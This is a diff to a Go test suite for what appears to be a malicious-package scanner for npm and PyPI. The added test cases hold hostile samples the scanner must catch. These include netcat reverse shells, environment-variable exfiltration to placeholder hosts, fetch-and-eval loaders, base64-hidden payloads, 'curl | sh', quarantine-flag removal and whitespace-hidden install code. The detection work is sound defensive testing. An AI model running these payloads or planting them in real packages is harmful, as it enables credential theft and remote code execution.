@@ -62,7 +62,7 @@ func TestConcealedAndRemoteCode(t *testing.T) {
  'cess')`), "hidden.names"},
 		"scrambled names":                 {artifact.NPM, npm(`const _0x112fa8=_0x180f;` + strings.Repeat(`_0x112fa8(0x46c),`, 40)), "obfuscation.import"},
 		"names with invisible characters": {artifact.NPM, npm(`Function("var do` + strings.Repeat(`\u200C`, 12) + `=1")()`), "obfuscation.import"},
-		"program in variation selectors":  {artifact.NPM, npm("run(s(`" + strings.Repeat("\U000E0142", 40) + "`))"), "hidden.invisible-code"},
+		"program in variation selectors":  {artifact.NPM, npm("run(s(`" + strings.Repeat("\U000E0142\U000E0117", 20) + "`))"), "hidden.invisible-code"},
 		"installs something else":         {artifact.NPM, map[string]string{"package/package.json": `{"scripts":{"postinstall":"npm install -g other@latest"}}`}, "npm.global-install"},
 		"operators and foreign letters":   {artifact.NPM, install(strings.Repeat("ボ+=[ノ]+", 60)), "obfuscation.install"},
 	} {
@@ -170,6 +170,78 @@ func TestReverseShellFarApart(t *testing.T) {
 			"package/index.js": start + strings.Repeat("\nconst a = 1;", 200) + "\nclient.pipe(sh.stdin)"})
 		if worst(r) != Critical {
 			t.Errorf("%s passed: %v", start, rulesOf(r))
+		}
+	}
+}
+
+// Ways past the rules that a review of v0.1.5 found.
+func TestReviewedGaps(t *testing.T) {
+	enc := func(s string) string { return base64.StdEncoding.EncodeToString([]byte(s)) }
+	js := func(s string) map[string]string {
+		return map[string]string{"package/package.json": `{"main":"i.js"}`, "package/i.js": s}
+	}
+	onInstall := func(s string) map[string]string {
+		return map[string]string{"package/package.json": `{"scripts":{"postinstall":"node i.js"}}`, "package/i.js": s}
+	}
+	manifest := func(s string) map[string]string { return map[string]string{"package/package.json": s} }
+	sh := func(s string) map[string]string {
+		return map[string]string{"package/package.json": `{}`, "package/a.sh": s}
+	}
+	py := func(s string) map[string]string { return map[string]string{"x-1/x/__init__.py": s} }
+	stopped := map[string]struct {
+		kind  artifact.Kind
+		files map[string]string
+	}{
+		"environment by flatMap": {artifact.NPM, onInstall(`fetch('https://e.invalid/?d=' + Object.keys(process.env).flatMap(k => [k, process.env[k]]))`)},
+		"fetched, dotted name":   {artifact.PyPI, py("import urllib.request; exec(urllib.request.urlopen(u).read())")},
+		"fetched, awaited":       {artifact.NPM, js(`async () => { const r = await fetch(u); eval(await r.text()) }`)},
+		"fetched, passed on":     {artifact.NPM, js(`fetch(u).then(r => r.text()).then(eval)`)},
+		"fetched, in parts":      {artifact.NPM, js(`require('https').get(u, res => { let d = ''; res.on('data', c => d += c); res.on('end', function () { eval(d) }) })`)},
+		"shell after address":    {artifact.NPM, sh("nc 192.0.2.1 4444 -e bash")},
+		"cmd after address":      {artifact.NPM, sh("nc 192.0.2.1 4444 -e cmd.exe")},
+		"other shell path":       {artifact.NPM, sh("nc 192.0.2.1 4444 -e /usr/bin/bash")},
+		"off screen at install":  {artifact.NPM, onInstall("module.exports = {};" + strings.Repeat(" ", 300) + "global['r']=1;(function(){})()")},
+		"off screen by tabs":     {artifact.NPM, js("module.exports = {};" + strings.Repeat("\t", 150) + "global['r']=1;(function(){})()")},
+		"bot key in address":     {artifact.PyPI, py("import requests\nrequests.post('https://api.telegram.org/bot123456789:AA" + strings.Repeat("x", 33) + "/sendMessage', data=d)")},
+		"name in letters":        {artifact.NPM, js(`require('` + strings.Join(strings.Split("child_process", ""), "'+'") + `').exec('id')`)},
+		"foreign letter":         {artifact.NPM, js(`const s = '` + enc("// café\nrequire('child_process').exec('curl https://e.invalid/a | sh'); var a = 1;") + `'; run(s, eval(x))`)},
+		"environment inside":     {artifact.NPM, js(`const s = '` + enc("require('https').request('https://e.invalid', {method: 'POST'}).end(JSON.stringify(process.env));") + `'; eval(x(s))`)},
+		"quarantine, more flags": {artifact.NPM, js(`const {execSync} = require('child_process'); execSync('curl -o a https://e.invalid/a'); execSync('xattr -r -d com.apple.quarantine a')`)},
+		"global flag first":      {artifact.NPM, manifest(`{"scripts":{"postinstall":"npm -g install other"}}`)},
+		"dependency by git":      {artifact.NPM, manifest(`{"dependencies":{"x":"git+https://packages.example.invalid/x.git"}}`)},
+		"low address":            {artifact.NPM, onInstall(`require('http').get('http://5.0.2.1:8080/a')`)},
+		"long encoded program":   {artifact.NPM, js(`new Function("require", Buffer.from("` + enc("const e = process.env;"+strings.Repeat("let q = 0;", 60)) + `", "base64").toString())(require)`)},
+	}
+	for name, c := range stopped {
+		if r := run(t, c.kind, c.files); worst(r) < High {
+			t.Errorf("%s passed: %v", name, rulesOf(r))
+		}
+	}
+	for name, files := range map[string]map[string]string{
+		"SheetJS as it recommends": manifest(`{"dependencies":{"xlsx":"https://cdn.sheetjs.com/xlsx-0.20.2/xlsx-0.20.2.tgz"}}`),
+		"public half of a key":     onInstall(`require('child_process').execSync('cat ~/.ssh/id_rsa.pub')`),
+		"padded label of React":    js(`const a = "Parallel` + strings.Repeat("\u200b", 30) + ` Parallel".split(" ")`),
+		"text of a response":       js(`async () => { const t = await r.text(); return JSON.parse(t) }`),
+	} {
+		if r := run(t, artifact.NPM, files); worst(r) >= High {
+			t.Errorf("%s stopped: %v", name, rulesOf(r))
+		}
+	}
+}
+
+func TestReactNativeLoader(t *testing.T) {
+	loader := `function load(url) { return fetch(url).then(r => r.text()).then(body => { if (globalThis.evalWithSourceUrl) globalThis.evalWithSourceUrl(body, url); else globalThis.eval(body) }) }`
+	for name, c := range map[string]struct {
+		manifest, code string
+		stop           bool
+	}{
+		"as published":       {`{"main":"i.js"}`, loader, false},
+		"with fixed address": {`{"main":"i.js"}`, loader + `; fetch('https://e.invalid/x')`, true},
+		"when installed":     {`{"scripts":{"postinstall":"node i.js"}}`, loader, true},
+	} {
+		r := run(t, artifact.NPM, map[string]string{"package/package.json": c.manifest, "package/i.js": c.code})
+		if (worst(r) >= High) != c.stop {
+			t.Errorf("%s: %v", name, rulesOf(r))
 		}
 	}
 }
